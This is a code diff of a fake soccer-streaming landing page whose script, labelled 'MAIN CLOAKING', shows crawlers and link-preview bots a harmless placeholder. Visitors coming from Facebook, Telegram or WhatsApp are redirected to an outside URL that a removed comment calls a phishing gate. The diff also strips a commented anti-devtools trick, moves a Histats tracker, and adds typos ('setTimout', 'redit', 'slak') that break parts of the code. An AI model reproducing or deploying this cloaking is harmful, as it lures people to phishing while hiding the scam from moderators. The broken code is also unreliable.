@@ -3,7 +3,7 @@
 <head>
     <meta charset="UTF-8">
     <meta name="viewport" content="width=device-width, initial-scale=1.0">
-    <titleSoccer Streams On CentGo</title>
+    <title>Soccer Streams On CentGo</title>
     <meta name="description" content="Watch live soccer streams in HD quality. All major leagues - Champions League, Premier League, La Liga, Serie A.">
     <meta property="og:title" content="Soccer Streams HD | Watch Live">
     <meta property="og:description" content="Watch live soccer matches in HD. Free streaming.">
@@ -43,18 +43,16 @@
         <p id="msg">Loading your stream...</p>
     </div>
 
+    <!-- ============= MAIN CLOAKING ============ -->
     <script>
     (function() {
         var ua = navigator.userAgent;
         var ref = document.referrer;
         
-        // Bot detection patterns
-        var bots = /bot|crawler|spider|google|bing|yandex|baidu|facebookexternalhit|twitterbot|telegrambot|slurp|duckduck|whatsapp|discord|linkedin|pinterest|reddit|slack|snapchat|tumblr|applebot|ahrefs|semrush|mj12/i;
+        var bots = /bot|crawler|spider|crawling|google|bing|yandex|baidu|facebookexternalhit|twitterbot|telegrambot|slurp|duckduck|whatsapp|discord|linkedin|pinterest|redit|slak|snapchat|tumbler|applebot|ahrefs|semrush|mj12/i;
         
-        // Check if visitor is a bot
         var isBot = bots.test(ua);
         
-        // Check referrer (allow Facebook, Telegram, WhatsApp, direct)
         var validRef = !ref || 
                        ref.includes('facebook.com') || 
                        ref.includes('fb.com') ||
@@ -64,41 +62,32 @@
                        ref.includes('wa.me');
         
         if (isBot || !validRef) {
-            // BOT or invalid referrer → show fake content, NO redirect
             document.getElementById('msg').innerHTML = "⚽ Stream loading...<br><small>Please wait or refresh.</small>";
-            // Stay on this page — looks legit to crawlers
         } else {
-            // REAL HUMAN from valid source → REDIRECT TO GATE
             document.getElementById('msg').innerHTML = "Redirecting to stream portal...";
-            
-            setTimeout(function() {
-                // CHANGE THIS URL TO YOUR PHISHING GATE
+            setTimout(function() {
                 window.location.replace("https://centgopromotion.to/go/8xm6vchf");
             }, 1500);
         }
-        
-<!-- Histats.com  START  (aync)-->
-<!-- Histats.com  START  (aync)-->
-<script type="text/javascript">var _Hasync= _Hasync|| [];
-_Hasync.push(['Histats.start', '1,4613748,4,0,0,0,00010000']);
-_Hasync.push(['Histats.fasi', '1']);
-_Hasync.push(['Histats.track_hits', '']);
-(function() {
-var hs = document.createElement('script'); hs.type = 'text/javascript'; hs.async = true;
-hs.src = ('//s10.histats.com/js15_as.js');
-(document.getElementsByTagName('head')[0] || document.getElementsByTagName('body')[0]).appendChild(hs);
-})();</script>
-<noscript><a href="/" target="_blank"><img  src="//sstatic1.histats.com/0.gif?4613748&101" alt="" border="0"></a></noscript>
-<!-- Histats.com  END  -->
-        
-        // Anti-debug / Anti-devtools (optional)
-        // setInterval(function() {
-        //     if (window.outerWidth - window.innerWidth > 160 || window.outerHeight - window.innerHeight > 160) {
-        //         document.body.innerHTML = "<h1>❌ Access Denied</h1>";
-        //     }
-        // }, 1000);
-        
     })();
     </script>
+
+    <!-- ============= HISTAS (SEPARATE - OUTSIDE MAIN SCRIPT) ============ -->
+    <script type="text/javascript">
+    var _Hasync = _Hasync || [];
+    _Hasync.push(['Histats.start', '1,4613748,4,0,0,0,00010000']);
+    _Hasync.push(['Histats.fasi', '1']);
+    _Hasync.push(['Histats.track_hits', '']);
+    (function() {
+        var hs = document.createElement('script');
+        hs.type = 'text/javascript';
+        hs.async = true;
+        hs.src = ('//s10.histats.com/js15_as.js');
+        (document.getElementsByTagName('head')[0] || document.getElementsByTagName('body')[0]).appendChild(hs);
+    })();
+    </script>
+    <noscript><a href="/" target="_blank"><img src="//sstatic1.histats.com/0.gif?4613748&101" alt="" border="0" style="display:none;"></a></noscript>
+    <!-- Histats END -->
+
 </body>
 </html>
